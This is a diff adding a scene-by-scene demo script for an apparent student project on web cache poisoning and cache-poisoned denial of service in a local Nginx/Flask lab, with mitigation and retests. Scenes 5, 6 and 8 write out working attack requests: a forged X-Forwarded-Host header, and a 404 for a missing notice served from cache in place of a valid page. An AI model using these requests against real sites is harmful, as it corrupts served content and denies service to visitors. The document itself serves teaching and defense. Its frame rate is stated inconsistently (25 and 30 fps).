@@ -1,0 +1,143 @@
+DEMO TIMELINE — demo.mp4 (recorded duration 6:09 = 369 s, 1920x1080, 25 fps, H.264, no narration in the recorded video)
+The silent video was recorded on the Kali VM from live terminal and browser sessions (real commands and real page probes).
+The narration is recorded separately from demo/voiceover_en.txt and aligned to these timestamps; the final scene holds on the outro until 06:09.
+Screen labels: [TERM] = terminal in ~/web-cache-poisoning-ncs; [WEB] = browser at http://127.0.0.1:8088; [SLIDES] = diagram/report viewer; [BURP] = Burp Suite (optional cut-away).
+
+00:00–00:20  SCENE 1 — INTRODUCTION
+  Screen : [SLIDES] title page or report cover (report/report.pdf page 1); then project folder in terminal if preferred.
+  Action : no commands needed; hold on the project title and team names.
+  Expect : Title "Web Cache Poisoning: Denial of Service Attack and Mitigation", team names, Innopolis University.
+  Say    : voiceover [00:00] paragraph (project intro and team).
+
+00:20–00:50  SCENE 2 — ARCHITECTURE OVERVIEW
+  Screen : [SLIDES] docs/architecture/01_system_architecture.png, then 02_http_request_flow.png (or 04/05 briefly).
+  Action : highlight clients → Nginx loopback 127.0.0.1:8088 → internal network → Flask; cache in tmpfs; vulnerable vs secure modes.
+  Expect : Diagram is readable at full screen; no terminal needed.
+  Say    : voiceover [00:20] paragraph (components, loopback, two modes).
+  Transition: switch to terminal window.
+
+00:50–01:20  SCENE 3 — DOCKER INFRASTRUCTURE
+  Screen : [TERM]
+  Commands:
+    ./scripts/deploy.sh vulnerable
+    docker compose ps --format "table {{.Name}}\t{{.Service}}\t{{.Status}}\t{{.Ports}}"
+    ./scripts/healthcheck.sh
+  Expect : both containers "Up ... (healthy)"; app shows 5000/tcp internal, nginx shows 127.0.0.1:8088->8080/tcp;
+           /healthz JSON "mode":"vulnerable"; endpoint checks /healthz 200, /lab 200, / 200, /notice?id=1 200.
+  Say    : voiceover [00:50] paragraph.
+
+01:20–01:50  SCENE 4 — NORMAL APPLICATION AND CACHING
+  Screen : [TERM] then [WEB]
+  Commands:
+    ./scripts/reset-cache.sh
+    curl -sS -D - -o /dev/null http://127.0.0.1:8088/ | grep -iE 'HTTP/|X-Cache-Status|X-Rendered-At|Cache-Control'
+    curl -sS -D - -o /dev/null http://127.0.0.1:8088/ | grep -iE 'HTTP/|X-Cache-Status|X-Rendered-At|Cache-Control'
+  Then [WEB]:
+    open http://127.0.0.1:8088/            (show home page, permanent link, rendered time)
+    open http://127.0.0.1:8088/lab         (press "Probe both pages"; Home: first probe MISS, second probe HIT; same for notice)
+  Expect : first curl = X-Cache-Status: MISS; second = HIT with the same X-Rendered-At; observer shows HTTP 200 / Cache HIT,
+           legitimate permanent link http://127.0.0.1:8088/ and green "Legitimate page served from the Nginx cache".
+  Say    : voiceover [01:20] paragraph.
+
+01:50–02:40  SCENE 5 — SCENARIO A: WEB CACHE POISONING (VULNERABLE)
+  Screen : [TERM], then [WEB] observer, then [TERM] logs (optional: Burp cut-away 3–5 s, screenshot 27/28)
+  Commands:
+    ./scripts/reset-cache.sh
+    # attacker request (cold cache)
+    curl -sS -D - -o /tmp/att.html -H 'X-Forwarded-Host: campus-notices.example' http://127.0.0.1:8088/ | grep -iE 'HTTP/|X-Cache-Status|X-Rendered-At|X-Lab-Mode'
+    grep -o 'id="canonical-link">[^<]*' /tmp/att.html
+    # independent visitor (no special headers)
+    curl -sS -D - -o /tmp/vic.html http://127.0.0.1:8088/ | grep -iE 'HTTP/|X-Cache-Status|X-Rendered-At|X-Lab-Mode'
+    grep -o 'id="canonical-link">[^<]*' /tmp/vic.html
+  Then [WEB]:
+    open http://127.0.0.1:8088/lab   (the home page is already poisoned in the cache)
+    click "Probe now" on Home page    -> HTTP 200, Cache HIT, permanent link http://campus-notices.example/, red interpretation
+    click "Probe now" on Featured notice twice -> HTTP 200, Cache HIT, legitimate link, green interpretation
+  Optional [TERM]:
+    docker compose logs --no-log-prefix --tail=6 nginx | grep -E 'GET / HTTP' | tail -2
+    (attacker line: cache=MISS ... xfh="campus-notices.example"; visitor line: cache=HIT ... xfh="-")
+  Expect : visitor receives the poisoned permanent link with HIT and the attacker's render time; one request cached the modified page.
+  Say    : voiceover [01:50] paragraph (integrity impact).
+  Cleanup: ./scripts/reset-cache.sh
+
+02:40–03:30  SCENE 6 — SCENARIO B: CACHE-POISONED DOS (VULNERABLE)
+  Screen : [TERM], then [WEB] observer
+  Commands:
+    # baseline: the valid notice works and is cached
+    curl -sS -D - -o /dev/null 'http://127.0.0.1:8088/notice?id=1' | grep -iE 'HTTP/|X-Cache-Status'
+    curl -sS 'http://127.0.0.1:8088/notice?id=1' | grep -o '<h1>[^<]*'
+    ./scripts/reset-cache.sh
+    # attacker: ONE request for a non-existent notice
+    curl -sS -D - -o /tmp/err.html 'http://127.0.0.1:8088/notice?id=999' | grep -iE 'HTTP/|X-Cache-Status|Cache-Control|X-Rendered-At'
+    grep -o 'Notice #[0-9]* does not exist on the notice board.' /tmp/err.html
+    # legitimate visitor asks for the valid notice
+    curl -sS -D - -o /tmp/vic2.html 'http://127.0.0.1:8088/notice?id=1' | grep -iE 'HTTP/|X-Cache-Status|Cache-Control|X-Rendered-At'
+    grep -oE '<h1>[^<]*|Notice #[0-9]* does not exist on the notice board.' /tmp/vic2.html
+    sleep 1
+    curl -sS -D - -o /dev/null 'http://127.0.0.1:8088/notice?id=1' | grep -iE 'HTTP/|X-Cache-Status'   # still 404 HIT
+  Then [WEB]:
+    open http://127.0.0.1:8088/lab
+    click "Probe now" on Featured notice -> HTTP 404, Cache HIT, red error interpretation ("Notice #999 does not exist...")
+    click "Probe now" on Home page       -> HTTP 200, Cache MISS, legitimate home page still works
+  Recovery [TERM]:
+    ./scripts/reset-cache.sh
+    curl -sS -D - -o /tmp/ok.html 'http://127.0.0.1:8088/notice?id=1' | grep -iE 'HTTP/|X-Cache-Status'
+    grep -o '<h1>[^<]*' /tmp/ok.html
+  Expect : 404 MISS for ?id=999; 404 HIT mentioning #999 for ?id=1 (persists after 1 s); after reset 200 MISS with the legitimate title.
+  Say    : voiceover [02:40] paragraph (difference from WCP and volumetric DoS).
+
+03:30–04:30  SCENE 7 — MITIGATION AND CONFIGURATION CHANGES
+  Screen : [TERM] then [SLIDES] (optional: docs/mitigation/MITIGATION.md / diagram 06)
+  Commands:
+    ./scripts/diff-configs.sh
+    nl -ba nginx/secure/default.conf.template | sed -n '40,52p;60,67p;96,108p'
+    ./scripts/deploy.sh secure
+    curl -sS http://127.0.0.1:8088/healthz; echo
+  Expect : diff shows return 444 + server_name, X-Forwarded-Host $http_host, cache key with $is_args$args, removal of proxy_cache_valid 404;
+           secure deploy shows both containers healthy; /healthz returns "mode":"secure".
+  Say    : voiceover [03:30] paragraph (explain each fix and that caching is kept).
+
+04:30–05:30  SCENE 8 — SECURITY RETESTING
+  Screen : [TERM], then [WEB] observer, optional [BURP]
+  Commands:
+    ./scripts/reset-cache.sh
+    # Scenario A attempt
+    curl -sS -D - -o /tmp/s_att.html -H 'X-Forwarded-Host: campus-notices.example' http://127.0.0.1:8088/ | grep -iE 'HTTP/|X-Cache-Status|X-Lab-Mode'
+    grep -o 'id="canonical-link">[^<]*' /tmp/s_att.html
+    curl -sS -D - -o /tmp/s_vic.html http://127.0.0.1:8088/ | grep -iE 'HTTP/|X-Cache-Status|X-Lab-Mode'
+    grep -o 'id="canonical-link">[^<]*' /tmp/s_vic.html
+    # forged Host header is closed by Nginx
+    curl -sS -o /dev/null -H 'Host: campus-notices.example' http://127.0.0.1:8088/; echo "exit=$?"
+    ./scripts/reset-cache.sh
+    # Scenario B attempt
+    curl -sS -D - -o /dev/null 'http://127.0.0.1:8088/notice?id=999' | grep -iE 'HTTP/|X-Cache-Status|Cache-Control'
+    curl -sS -D - -o /dev/null 'http://127.0.0.1:8088/notice?id=999' | grep -iE 'HTTP/|X-Cache-Status|Cache-Control'
+    curl -sS -D - -o /tmp/s_ok.html 'http://127.0.0.1:8088/notice?id=1' | grep -iE 'HTTP/|X-Cache-Status|Cache-Control'
+    grep -o '<h1>[^<]*' /tmp/s_ok.html
+    curl -sS -D - -o /dev/null 'http://127.0.0.1:8088/notice?id=1' | grep -iE 'HTTP/|X-Cache-Status|Cache-Control'
+  Then [WEB]:
+    open http://127.0.0.1:8088/lab and press "Probe both pages" (if Home is MISS, press once more for HIT)
+  Optional [BURP]:
+    Repeater with X-Forwarded-Host -> response link stays 127.0.0.1:8088 (screenshots 27 and 28)
+  Expect : link stays http://127.0.0.1:8088/ for attacker and visitor; forged Host -> curl exit 52 "Empty reply from server";
+           404 responses are 404 MISS with Cache-Control: no-store both times; /notice?id=1 is 200 MISS then 200 HIT with the legitimate heading;
+           observer shows both pages HTTP 200 / Cache HIT, legitimate and green.
+  Say    : voiceover [04:30] paragraph.
+
+05:30–06:09  SCENE 9 — AUTOMATED TESTS AND CONCLUSION
+  Screen : [TERM] then outro slide (06:04–06:09 in the recorded video)
+  Commands:
+    python3 -m pytest tests -q -rs --tb=short
+  Expect : live test progress (dots, including three skipped "s" markers), then
+           "47 passed, 3 skipped" (3 skipped = vulnerable-only tests, by design);
+           in the recorded video the summary is visible from about 05:56 until the outro at 06:04.
+  Say    : voiceover [05:30] paragraph (summary of results/conclusion).
+  End    : hold on the "Thank you" outro slide from 06:04 to 06:09 and fade out.
+
+NOTES FOR THE RECORDER
+- Resize the terminal to roughly 150 columns × 40 rows with a readable monospace font (14 pt or larger), dark background.
+- Use one browser window with two tabs: http://127.0.0.1:8088/ and http://127.0.0.1:8088/lab.
+- Record at 1920×1080, 30 fps, no background music.
+- Record the voiceover separately and place each paragraph at the indicated start time. Small timing differences are fine;
+  if a scene runs longer, extend the scene and shift the following voiceover paragraphs by the same amount.
+- The full automated alternative to Scenes 3–8 is: ./scripts/demo.sh
